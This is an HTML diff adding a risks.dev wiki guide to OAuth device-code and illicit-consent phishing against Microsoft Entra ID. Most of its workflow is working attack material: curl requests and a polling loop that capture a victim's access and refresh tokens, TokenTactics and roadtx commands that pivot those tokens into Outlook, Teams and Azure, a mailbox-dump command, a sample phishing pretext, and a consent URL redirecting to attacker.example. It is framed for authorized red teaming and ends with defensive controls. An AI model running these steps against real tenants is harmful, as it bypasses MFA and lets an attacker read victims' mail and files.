@@ -1,0 +1,301 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Attacking OAuth with Device-Code Phishing | risks.dev</title>
+<meta name="description" content="Run OAuth 2.0 device-code and illicit-consent phishing attacks against Microsoft Entra ID, using TokenTactics-style tooling to steal access and refresh...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/attacking-oauth-with-device-code-phishing">
+<meta property="og:title" content="Attacking OAuth with Device-Code Phishing | risks.dev">
+<meta property="og:description" content="Run OAuth 2.0 device-code and illicit-consent phishing attacks against Microsoft Entra ID, using TokenTactics-style tooling to steal access and refresh...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/attacking-oauth-with-device-code-phishing">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/identity-access-management">Identity access management</a></nav>
+<h1>Attacking OAuth with Device-Code Phishing</h1>
+<p class="lead">Run OAuth 2.0 device-code and illicit-consent phishing attacks against Microsoft Entra ID, using TokenTactics-style tooling to steal access and refresh tokens, bypass MFA, and pivot across Microsoft 365 services. Use for authorized red-team engagements simulating device-code or consent-grant phishing against a tenant you have explicit written permission to test.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-defensive-recommendations">Defensive Recommendations</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 18, 2026: corrected the ROADtools package names.</p>
+</blockquote>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing, red-team engagements, and educational purposes only. Device-code and consent-grant phishing manipulate real users into authorizing attacker-controlled access to corporate identities. Execute only against tenants you own or have explicit written authorization (rules of engagement) to test. Unauthorized use violates the Computer Fraud and Abuse Act and equivalent laws worldwide.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>The OAuth 2.0 Device Authorization Grant (RFC 8628) was designed for input-constrained devices (smart TVs, CLI tools) that cannot easily present a browser-based login. A device requests a short <code>user_code</code> and a <code>device_code</code>, displays the <code>user_code</code> and a verification URL to the user, and polls the token endpoint while the user authenticates on a separate, fully-featured device. Attackers weaponize this flow: instead of a smart TV, the &quot;device&quot; is the attacker&#39;s machine. The attacker initiates the device-code request, then phishes a victim to visit the legitimate Microsoft verification page (<code>https://microsoft.com/devicelogin</code>) and enter the attacker-generated <code>user_code</code>. Because the victim authenticates on the genuine Microsoft login page — completing MFA — the resulting tokens are minted to the attacker&#39;s polling session. This bypasses MFA entirely: the second factor is satisfied by the victim, but the bearer tokens land with the attacker (mapped to MITRE ATT&amp;CK <strong>T1528 – Steal Application Access Token</strong>).</p>
+<p>Microsoft Threat Intelligence, Volexity, and Proofpoint documented sharp growth in device-code phishing through 2025, with Russia-aligned actors (tracked by Microsoft as Storm-2372) among the most prolific. Mandiant&#39;s M-Trends reporting similarly highlights OAuth token theft as a leading cloud initial-access vector. A closely related technique is the <strong>illicit consent grant</strong> (&quot;OAuth phishing&quot;): the attacker registers a multi-tenant app and tricks the victim into clicking an <code>/adminconsent</code> or user-consent URL, granting the malicious app delegated Microsoft Graph permissions (Mail.Read, Files.ReadWrite.All, offline_access) that persist independently of password resets. This skill covers both, plus token replay across Microsoft 365 services using TokenTactics and validation/access mapping with ROADtools.</p>
+<p>The defining property red teams exploit: access tokens minted via the device-code flow are valid for roughly 60–90 minutes, but the accompanying refresh token (with <code>offline_access</code> scope) survives for up to 90 days and can be redeemed for fresh tokens against any first-party resource the client is allowed to request — Outlook, SharePoint, Teams, Azure Resource Manager — enabling durable, MFA-surviving access.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During an authorized red-team or assumed-breach engagement targeting Microsoft 365 / Entra ID where social-engineering is in scope</li>
+<li>When validating Conditional Access policies, MFA enforcement, and token-protection controls against real phishing techniques</li>
+<li>When testing whether an organization restricts the OAuth device-code flow or blocks unverified multi-tenant app consent</li>
+<li>When demonstrating MFA-bypass risk to justify phishing-resistant authentication (FIDO2) and token-binding controls</li>
+<li>When building detections (paired with the blue-team <a href="/wiki/guides/hunting-saas-sso-token-abuse">hunting-saas-sso-token-abuse</a> skill) and you need realistic telemetry</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization / rules of engagement explicitly permitting phishing and token theft against the target tenant</li>
+<li>A controlled pretext-delivery channel (sanctioned phishing infrastructure or an internal test mailbox)</li>
+<li>Linux or Windows attacker host with Python 3.8+ and PowerShell 7+</li>
+<li>TokenTactics (PowerShell) and ROADtools (Python) installed:<pre tabindex="0"><code># ROADtools (roadrecon + roadtx) — Dirk-jan Mollema / Outsider Security
+pip install roadrecon roadtx
+roadtx --help
+
+# TokenTactics v2 (rvrsh3ll)
+git clone https://github.com/rvrsh3ll/TokenTactics.git
+pwsh -c &quot;Import-Module ./TokenTactics/TokenTactics.psd1&quot;</code></pre>
+</li>
+<li>Familiarity with OAuth 2.0 grant types, JWT structure, and Microsoft Graph scopes</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Initiate an OAuth device-code request against Entra ID using a first-party client ID</li>
+<li>Deliver a credible pretext that drives the victim to the genuine Microsoft device-login page</li>
+<li>Poll the token endpoint and capture the victim&#39;s access and refresh tokens</li>
+<li>Refresh tokens across Microsoft 365 resources (Graph, Outlook, Azure management) to expand access</li>
+<li>Execute the illicit-consent variant by registering and phishing consent for a malicious multi-tenant app</li>
+<li>Enumerate accessible resources and data with ROADtools to demonstrate impact</li>
+<li>Document MFA bypass and produce remediation recommendations</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID</th>
+<th>Technique</th>
+<th>Application in this skill</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1528</td>
+<td>Steal Application Access Token</td>
+<td>Phishing the device-code flow / consent grant yields attacker-controlled OAuth access and refresh tokens that are reused to access cloud services without re-authenticating</td>
+</tr>
+</tbody></table></div>
+<p>Related techniques frequently chained: <strong>T1566</strong> Phishing (delivery), <strong>T1550.001</strong> Application Access Token (replaying stolen tokens), <strong>T1098.003</strong> Account Manipulation: Additional Cloud Roles (consent grant persistence).</p>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-phase-1-initiate-the-device-code-request">Phase 1: Initiate the Device-Code Request</h3>
+<p>The attacker requests a device code from Entra ID, choosing a first-party client that the victim implicitly trusts. The Microsoft Office client ID <code>d3590ed6-52b3-4102-aeff-aad2292ab01c</code> is commonly used because it is pre-authorized for broad first-party resources.</p>
+<ol>
+<li><p>Request a device code directly via the token endpoint:</p>
+<pre tabindex="0"><code># client_id = Microsoft Office; scope requests offline_access for a long-lived refresh token
+curl -s -X POST \
+  'https://login.microsoftonline.com/organizations/oauth2/v2.0/devicecode' \
+  -d 'client_id=d3590ed6-52b3-4102-aeff-aad2292ab01c' \
+  -d 'scope=https://graph.microsoft.com/.default offline_access' | tee devicecode.json</code></pre>
+</li>
+<li><p>The JSON response contains the fields you weaponize:</p>
+<pre tabindex="0"><code>{
+  &quot;user_code&quot;: &quot;B7HVQXKZ2&quot;,
+  &quot;device_code&quot;: &quot;GMMhmHCXhWEzkobqIHGG_EnNYYsAkukHspeYUk9E8...&quot;,
+  &quot;verification_uri&quot;: &quot;https://microsoft.com/devicelogin&quot;,
+  &quot;expires_in&quot;: 900,
+  &quot;interval&quot;: 5,
+  &quot;message&quot;: &quot;To sign in, use a web browser to open the page https://microsoft.com/devicelogin and enter the code B7HVQXKZ2 to authenticate.&quot;
+}</code></pre>
+</li>
+<li><p>Note the 15-minute (<code>expires_in: 900</code>) validity window — the pretext must drive the victim to authenticate quickly.</p>
+<p>Equivalent using TokenTactics (handles polling automatically):</p>
+<pre tabindex="0"><code>Import-Module ./TokenTactics/TokenTactics.psd1
+# Generates a device code and begins polling; prints the user_code to phish
+Get-AzureToken -Client MSGraph</code></pre>
+</li>
+</ol>
+<h3 id="s-phase-2-deliver-the-pretext">Phase 2: Deliver the Pretext</h3>
+<p>The phishing message must NOT contain a credential-harvesting link — the victim authenticates on the real Microsoft page, which is what defeats user suspicion and MFA.</p>
+<ol>
+<li>Craft a pretext that references the genuine <code>https://microsoft.com/devicelogin</code> URL and the <code>user_code</code> (e.g., &quot;IT is enrolling your account in the new Teams Rooms device; open microsoft.com/devicelogin and enter code B7HVQXKZ2 within 15 minutes&quot;).</li>
+<li>Send through sanctioned phishing infrastructure. Hyperlinked codes/URLs frequently land in spam, so present the URL and code as plain text.</li>
+<li>Time delivery to the start of a polling cycle so the code is fresh.</li>
+</ol>
+<h3 id="s-phase-3-poll-and-capture-tokens">Phase 3: Poll and Capture Tokens</h3>
+<p>While the victim authenticates and approves, poll the token endpoint with the <code>device_code</code> until tokens are issued.</p>
+<ol>
+<li>Poll at the server-specified <code>interval</code> (5 seconds); <code>authorization_pending</code> is expected until the victim completes sign-in:<pre tabindex="0"><code>DEVICE_CODE=$(python -c &quot;import json;print(json.load(open('devicecode.json'))['device_code'])&quot;)
+while true; do
+  RESP=$(curl -s -X POST \
+    'https://login.microsoftonline.com/organizations/oauth2/v2.0/token' \
+    -d 'grant_type=urn:ietf:params:oauth:grant-type:device_code' \
+    -d 'client_id=d3590ed6-52b3-4102-aeff-aad2292ab01c' \
+    -d &quot;device_code=${DEVICE_CODE}&quot;)
+  echo &quot;$RESP&quot; | grep -q access_token &amp;&amp; { echo &quot;$RESP&quot; &gt; tokens.json; break; }
+  echo &quot;$RESP&quot; | grep -q authorization_pending || echo &quot;$RESP&quot;
+  sleep 5
+done</code></pre>
+</li>
+<li>On success the response yields <code>access_token</code>, <code>refresh_token</code>, <code>id_token</code>, <code>expires_in</code>, and the granted <code>scope</code>.</li>
+<li>Decode the access token to confirm the captured identity, audience, and scopes:<pre tabindex="0"><code>python -c &quot;import json,base64;p=json.load(open('tokens.json'))['access_token'].split('.')[1];print(json.loads(base64.urlsafe_b64decode(p+'=='*(-len(p)%4))))&quot;</code></pre>
+</li>
+</ol>
+<h3 id="s-phase-4-refresh-across-microsoft-365-resources">Phase 4: Refresh Across Microsoft 365 Resources</h3>
+<p>The refresh token (with <code>offline_access</code>) can be redeemed for tokens scoped to other first-party resources, expanding access beyond the original scope.</p>
+<ol>
+<li>Use TokenTactics refresh functions to pivot the refresh token to specific services:<pre tabindex="0"><code># $response holds the device-code result from Get-AzureToken
+$rt = $response.refresh_token
+Invoke-RefreshToOutlookToken          -domain target.com -refreshToken $rt   # mailbox access
+Invoke-RefreshToMSGraphToken          -domain target.com -refreshToken $rt   # Graph
+Invoke-RefreshToMSTeamsToken          -domain target.com -refreshToken $rt   # Teams
+Invoke-RefreshToAzureCoreManagementToken -domain target.com -refreshToken $rt # ARM
+Invoke-RefreshToSubstrateToken        -domain target.com -refreshToken $rt</code></pre>
+</li>
+<li>Equivalently with roadtx, redeem the refresh token for a new resource:<pre tabindex="0"><code>roadtx refreshtokento \
+  -r &quot;$(python -c &quot;import json;print(json.load(open('tokens.json'))['refresh_token'])&quot;)&quot; \
+  -c d3590ed6-52b3-4102-aeff-aad2292ab01c \
+  -s https://graph.microsoft.com/.default</code></pre>
+</li>
+<li>Demonstrate mailbox access to prove impact (read-only, scoped to engagement rules):<pre tabindex="0"><code>Invoke-DumpOWAMailboxViaMSGraphApi -AccessToken $response.access_token -mailFolder Inbox</code></pre>
+</li>
+</ol>
+<h3 id="s-phase-5-illicit-consent-grant-variant">Phase 5: Illicit Consent Grant Variant</h3>
+<p>Instead of device-code, register a malicious multi-tenant app and phish the victim to consent to delegated Graph permissions for durable, password-reset-surviving access.</p>
+<ol>
+<li>Register a multi-tenant app in an attacker tenant requesting delegated scopes such as <code>Mail.Read</code>, <code>Files.ReadWrite.All</code>, <code>offline_access</code>.</li>
+<li>Build a user-consent URL and phish it:<pre tabindex="0"><code>https://login.microsoftonline.com/common/oauth2/v2.0/authorize?
+  client_id=&lt;ATTACKER_APP_ID&gt;
+  &amp;response_type=code
+  &amp;redirect_uri=https://attacker.example/callback
+  &amp;response_mode=query
+  &amp;scope=offline_access%20Mail.Read%20Files.ReadWrite.All
+  &amp;state=12345</code></pre>
+</li>
+<li>When the victim consents, exchange the returned <code>code</code> for tokens:<pre tabindex="0"><code>curl -s -X POST 'https://login.microsoftonline.com/common/oauth2/v2.0/token' \
+  -d 'client_id=&lt;ATTACKER_APP_ID&gt;' \
+  -d 'grant_type=authorization_code' \
+  -d 'code=&lt;AUTH_CODE&gt;' \
+  -d 'redirect_uri=https://attacker.example/callback' \
+  -d 'client_secret=&lt;APP_SECRET&gt;' \
+  -d 'scope=offline_access Mail.Read Files.ReadWrite.All'</code></pre>
+</li>
+<li>The consented OAuth grant persists as a service-principal grant in the victim tenant until an admin revokes it (<code>Remove-MgServicePrincipalOauth2PermissionGrant</code>).</li>
+</ol>
+<h3 id="s-phase-6-enumerate-impact-with-roadtools">Phase 6: Enumerate Impact with ROADtools</h3>
+<ol>
+<li>Authenticate roadrecon with the captured token / refresh token and dump the directory:<pre tabindex="0"><code>roadrecon auth --refresh-token &quot;$(python -c &quot;import json;print(json.load(open('tokens.json'))['refresh_token'])&quot;)&quot; \
+  -c d3590ed6-52b3-4102-aeff-aad2292ab01c
+roadrecon gather
+roadrecon gui   # browse users, groups, app registrations, role assignments</code></pre>
+</li>
+<li>Identify high-value access: role assignments, owned applications, accessible SharePoint sites, and additional consent grants.</li>
+<li>Record exactly what data and roles the stolen tokens reached for the engagement report.</li>
+</ol>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>TokenTactics v2</td>
+<td>Generate device codes and refresh tokens across M365 services</td>
+<td><a href="https://github.com/rvrsh3ll/TokenTactics" rel="nofollow noopener">https://github.com/rvrsh3ll/TokenTactics</a></td>
+</tr>
+<tr>
+<td>ROADtools (roadrecon / roadtx)</td>
+<td>Token exchange, directory enumeration, access mapping</td>
+<td><a href="https://github.com/dirkjanm/ROADtools" rel="nofollow noopener">https://github.com/dirkjanm/ROADtools</a></td>
+</tr>
+<tr>
+<td>AADInternals</td>
+<td>Entra ID attack/recon PowerShell toolkit</td>
+<td><a href="https://github.com/Gerenios/AADInternals" rel="nofollow noopener">https://github.com/Gerenios/AADInternals</a></td>
+</tr>
+<tr>
+<td>RFC 8628</td>
+<td>OAuth 2.0 Device Authorization Grant specification</td>
+<td><a href="https://datatracker.ietf.org/doc/html/rfc8628" rel="nofollow noopener">https://datatracker.ietf.org/doc/html/rfc8628</a></td>
+</tr>
+<tr>
+<td>Microsoft / Storm-2372 advisory</td>
+<td>Device-code phishing campaign analysis</td>
+<td><a href="https://www.microsoft.com/en-us/security/blog/" rel="nofollow noopener">https://www.microsoft.com/en-us/security/blog/</a></td>
+</tr>
+<tr>
+<td>Mandiant M-Trends</td>
+<td>OAuth token theft trend reporting</td>
+<td><a href="https://cloud.google.com/security/resources/m-trends" rel="nofollow noopener">https://cloud.google.com/security/resources/m-trends</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-defensive-recommendations">Defensive Recommendations</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Control</th>
+<th>Effect</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Conditional Access policy blocking the device-code flow (<code>authenticationFlows</code>) for users who do not need it</td>
+<td>Removes the attack surface for most users</td>
+</tr>
+<tr>
+<td>Phishing-resistant MFA (FIDO2 / passkeys) + token protection (token binding)</td>
+<td>Bound tokens cannot be replayed off the victim device</td>
+</tr>
+<tr>
+<td>Restrict user consent to verified publishers / require admin consent</td>
+<td>Blocks illicit-consent grants</td>
+</tr>
+<tr>
+<td>Sign-in frequency + shorter session lifetimes on untrusted networks</td>
+<td>Limits refresh-token longevity</td>
+</tr>
+<tr>
+<td>Monitor <code>AADNonInteractiveUserSignInLogs</code> for device-code grants and anomalous token use</td>
+<td>Detection (see <a href="/wiki/guides/hunting-saas-sso-token-abuse">hunting-saas-sso-token-abuse</a>)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Device-code request returned a valid <code>user_code</code> and <code>device_code</code></li>
+<li><input disabled="" type="checkbox"> Pretext delivered referencing the genuine Microsoft device-login page (no harvesting link)</li>
+<li><input disabled="" type="checkbox"> Token endpoint polled and <code>access_token</code> + <code>refresh_token</code> captured</li>
+<li><input disabled="" type="checkbox"> Access token decoded to confirm captured identity, audience, and scopes</li>
+<li><input disabled="" type="checkbox"> Refresh token successfully exchanged for at least one additional M365 resource</li>
+<li><input disabled="" type="checkbox"> MFA bypass demonstrated (victim completed MFA; attacker holds usable tokens)</li>
+<li><input disabled="" type="checkbox"> Illicit-consent variant tested or documented as out of scope</li>
+<li><input disabled="" type="checkbox"> Accessible resources enumerated with ROADtools and recorded</li>
+<li><input disabled="" type="checkbox"> Remediation recommendations (CA device-code block, FIDO2, consent restrictions) delivered</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/identity-access-management">Identity access management</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>attacking-oauth-with-device-code-phishing</code></li>
+<li>MITRE ATT&amp;CK: T1528</li>
+<li>NIST CSF: PR.AA-03</li>
+<li>Tools: <a href="/wiki/security-tools#t-tokentactics-v2">TokenTactics v2</a>, <a href="/wiki/security-tools#t-roadtools-roadrecon-roadtx">ROADtools (roadrecon / roadtx)</a>, <a href="/wiki/security-tools#t-aadinternals">AADInternals</a>, <a href="/wiki/security-tools#t-rfc-8628">RFC 8628</a>, <a href="/wiki/security-tools#t-microsoft-storm-2372-advisory">Microsoft / Storm-2372 advisory</a>, <a href="/wiki/security-tools#t-mandiant-m-trends">Mandiant M-Trends</a></li>
+<li><a href="/skills/attacking-oauth-with-device-code-phishing/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-suspicious-oauth-application-consent">Detecting Suspicious OAuth Application Consent</a></li><li><a href="/wiki/guides/detecting-oauth-token-theft">Detecting OAuth Token Theft</a></li><li><a href="/wiki/guides/hunting-saas-sso-token-abuse">Hunting SaaS SSO Token Abuse</a></li><li><a href="/wiki/guides/performing-initial-access-with-evilginx3">Performing Initial Access with EvilGinx3</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-adversary-in-the-middle-phishing-detection">Performing Adversary-in-the-Middle Phishing Detection</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
